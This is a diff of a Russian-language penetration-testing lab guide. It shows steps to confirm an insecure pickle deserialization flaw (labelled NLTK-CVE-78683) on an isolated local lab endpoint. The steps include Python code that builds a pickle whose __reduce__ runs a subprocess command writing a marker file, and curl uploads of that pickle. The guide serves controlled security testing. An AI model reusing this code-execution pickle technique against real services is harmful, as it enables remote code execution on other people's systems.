@@ -37,7 +37,7 @@ ffuf выдаёт только кандидатов. Подтвердите ка
 
 1. Подготовить маленький невалидный pickle для negative control. Команда создаёт только файл из сериализованного пустого словаря:
 
-   \`\`\`bash
+   ```bash
    python3 - <<'PY'
    import pickle
    from pathlib import Path
@@ -45,21 +45,21 @@ ffuf выдаёт только кандидатов. Подтвердите ка
    PY
    file lab-model-invalid.pkl
    sha256sum lab-model-invalid.pkl
-   \`\`\`
+   ```
 
 2. Отправить negative-control файл только на обнаруженный изолированный маршрут LAB. Он должен завершиться контролируемой ошибкой, не traceback:
 
-   \`\`\`bash
+   ```bash
    curl -sS -D lab06-invalid.headers -o lab06-invalid.json -b reader.cookies -F 'model=@lab-model-invalid.pkl;type=application/octet-stream' http://127.0.0.1:8001/_lab/cve/nltk-model/
    head -n 1 lab06-invalid.headers
    cat lab06-invalid.json
-   \`\`\`
+   ```
 
    Этот маршрут является специальным upstream fixture. Не отправляйте pickle на штатные audio upload endpoints.
 
 3. Создать локальный benign marker payload inline-командой Python в Kali. Отдельный checkout проекта и перенос генератора на Kali не требуются. Payload использует только фиксированный printf, создающий один marker-файл в /tmp:
 
-   \`\`\`bash
+   ```bash
    python3 - <<'PY'
    import pickle
    import subprocess
@@ -72,15 +72,15 @@ ffuf выдаёт только кандидатов. Подтвердите ка
 
    Path("lab-model.pkl").write_bytes(pickle.dumps(MarkerPayload()))
    PY
-   \`\`\`
+   ```
 
 4. Перед отправкой проверить __reduce__ и содержимое артефакта. Payload должен содержать только указанную фиксированную команду printf; он не читает файлы, секреты и environment, не открывает сеть и не создаёт persistence:
 
-   \`\`\`bash
+   ```bash
    python3 -m pickletools lab-model.pkl | sed -n '1,100p'
    sha256sum lab-model.pkl
    file lab-model.pkl
-   \`\`\`
+   ```
 
    Обработчик читает и удаляет marker-файл после обработки. Не заменяйте команду на другие операции и не используйте сторонние pickle.
 
@@ -90,12 +90,12 @@ ffuf выдаёт только кандидатов. Подтвердите ка
 
 1. Отправить созданный benign payload с reader session:
 
-   \`\`\`bash
+   ```bash
    curl -sS -D lab06-nltk.headers -o lab06-nltk.json -b reader.cookies -F 'model=@lab-model.pkl;type=application/octet-stream' http://127.0.0.1:8001/_lab/cve/nltk-model/
    head -n 1 lab06-nltk.headers
    cat lab06-nltk.json
    sha256sum lab06-nltk.headers lab06-nltk.json lab-model.pkl
-   \`\`\`
+   ```
 
 2. Положительное доказательство — ответ содержит deserialization_path=TransitionParser.parse и proof=NLTK-CVE-78683-OK; это подтверждает достижение upstream vulnerable method на изолированном endpoint. Само по себе оно не доказывает уязвимость штатного бизнес-workflow. Если marker отсутствует или получен HTTP 400, зафиксируйте фактический результат как неподтверждённый.
 
